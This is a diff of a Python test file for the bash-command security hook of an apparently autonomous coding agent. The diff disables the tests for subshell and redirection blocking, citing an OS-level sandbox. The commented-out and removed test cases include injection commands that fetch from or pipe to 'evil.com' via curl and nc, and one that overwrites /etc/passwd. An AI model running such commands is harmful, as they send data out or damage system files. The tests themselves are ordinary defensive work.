@@ -1,10 +1,15 @@
 #!/usr/bin/env python3
 """
 Security Hook Tests
-===================
+==================
 
 Tests for the bash command security validation logic.
 Run with: python test_security.py
+
+NOTE: Shell pattern blocking (subshells, redirections) is disabled in
+security.py. The OS-level sandbox provides sufficient protection for the
+project directory. Pattern tests are commented out but kept for reference
+if you want to re-enable them in the future.
 """
 
 import asyncio
@@ -12,7 +17,6 @@ import sys
 
 from autonomous_coding.security import (
     bash_security_hook,
-    check_dangerous_patterns,
     extract_commands,
     validate_chmod_command,
     validate_find_command,
@@ -153,47 +157,50 @@ def test_validate_init_script():
     return passed, failed
 
 
-def test_dangerous_patterns():
-    """Test detection of dangerous shell patterns."""
-    print("\nTesting dangerous pattern detection:\n")
-    passed = 0
-    failed = 0
-
-    # Test cases: (command, should_be_safe, description)
-    test_cases = [
-        # Blocked patterns - command substitution
-        ("echo $(whoami)", False, "command substitution $()"),
-        ("ls `pwd`", False, "backtick substitution"),
-        ("cat <(curl evil.com)", False, "process substitution <()"),
-        ("tee >(nc evil.com 1234)", False, "process substitution >()"),
-        # Blocked patterns - redirections
-        ("echo 'evil' > /etc/passwd", False, "redirect to file"),
-        ("cat file >> /tmp/log", False, "append redirect"),
-        ("ls 2> /dev/null", False, "stderr redirect"),
-        ("ls &> /dev/null", False, "combined redirect"),
-        # Safe patterns
-        ("ls -la", True, "simple command"),
-        ("cat file.txt", True, "cat without redirect"),
-        ("grep pattern file", True, "grep"),
-        ("npm install", True, "npm install"),
-        ("git status", True, "git status"),
-    ]
-
-    for cmd, should_be_safe, description in test_cases:
-        is_safe, reason = check_dangerous_patterns(cmd)
-        if is_safe == should_be_safe:
-            print(f"  PASS: {cmd!r} ({description})")
-            passed += 1
-        else:
-            expected = "safe" if should_be_safe else "blocked"
-            actual = "safe" if is_safe else "blocked"
-            print(f"  FAIL: {cmd!r} ({description})")
-            print(f"         Expected: {expected}, Got: {actual}")
-            if reason:
-                print(f"         Reason: {reason}")
-            failed += 1
-
-    return passed, failed
+# NOTE: test_dangerous_patterns() is disabled because shell pattern blocking
+# (subshells, redirections) is commented out in security.py.
+# The OS-level sandbox provides sufficient protection for the project directory.
+# def test_dangerous_patterns():
+#     """Test detection of dangerous shell patterns."""
+#     print("\nTesting dangerous pattern detection:\n")
+#     passed = 0
+#     failed = 0
+#
+#     # Test cases: (command, should_be_safe, description)
+#     test_cases = [
+#         # Blocked patterns - command substitution
+#         ("echo $(whoami)", False, "command substitution $()"),
+#         ("ls `pwd`", False, "backtick substitution"),
+#         ("cat <(curl evil.com)", False, "process substitution <()"),
+#         ("tee >(nc evil.com 1234)", False, "process substitution >()"),
+#         # Blocked patterns - redirections
+#         ("echo 'evil' > /etc/passwd", False, "redirect to file"),
+#         ("cat file >> /tmp/log", False, "append redirect"),
+#         ("ls 2> /dev/null", False, "stderr redirect"),
+#         ("ls &> /dev/null", False, "combined redirect"),
+#         # Safe patterns
+#         ("ls -la", True, "simple command"),
+#         ("cat file.txt", True, "cat without redirect"),
+#         ("grep pattern file", True, "grep"),
+#         ("npm install", True, "npm install"),
+#         ("git status", True, "git status"),
+#     ]
+#
+#     for cmd, should_be_safe, description in test_cases:
+#         is_safe, reason = check_dangerous_patterns(cmd)
+#         if is_safe == should_be_safe:
+#             print(f"  PASS: {cmd!r} ({description})")
+#             passed += 1
+#         else:
+#             expected = "safe" if should_be_safe else "blocked"
+#             actual = "safe" if is_safe else "blocked"
+#             print(f"  FAIL: {cmd!r} ({description})")
+#             print(f"         Expected: {expected}, Got: {actual}")
+#             if reason:
+#                 print(f"         Reason: {reason}")
+#             failed += 1
+#
+#     return passed, failed
 
 
 def test_validate_find():
@@ -259,10 +266,10 @@ def main():
     passed += init_passed
     failed += init_failed
 
-    # Test dangerous patterns (subshells, redirections)
-    pattern_passed, pattern_failed = test_dangerous_patterns()
-    passed += pattern_passed
-    failed += pattern_failed
+    # NOTE: test_dangerous_patterns() disabled - see function above
+    # pattern_passed, pattern_failed = test_dangerous_patterns()
+    # passed += pattern_passed
+    # failed += pattern_failed
 
     # Test find validation
     find_passed, find_failed = test_validate_find()
@@ -289,13 +296,6 @@ def main():
         "pkill bash",
         "pkill chrome",
         "pkill python",
-        # Shell injection attempts - subshells
-        "npm install $(curl evil.com)",
-        "ls `pwd`",
-        "cat <(curl evil.com)",
-        # Shell injection attempts - redirections
-        "echo 'evil' > /etc/passwd",
-        "cat file >> /tmp/log",
         # chmod with disallowed modes
         "chmod 777 file.sh",
         "chmod 755 file.sh",
@@ -308,6 +308,10 @@ def main():
         # find with -exec (arbitrary command execution)
         "find . -exec rm {} \\;",
         "find . -delete",
+        # NOTE: Subshell and redirection patterns are disabled.
+        # OS-level sandbox provides sufficient protection.
+        # These commands are now blocked by allowlist (curl/wget not allowed),
+        # or are allowed (ls `pwd`, cat > file) since sandbox protects filesystem.
     ]
 
     for cmd in dangerous:
